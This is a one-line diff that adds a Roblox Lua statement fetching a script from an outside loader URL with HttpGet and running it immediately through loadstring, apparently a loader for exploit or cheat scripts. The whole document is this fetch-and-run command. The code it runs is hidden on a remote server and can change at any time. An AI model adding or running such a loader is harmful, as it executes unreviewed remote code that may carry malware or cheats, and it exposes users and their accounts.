@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://flowauth.net/v1/loaders/a48d38d056b9925d3e785c55db776c85.lua"))()
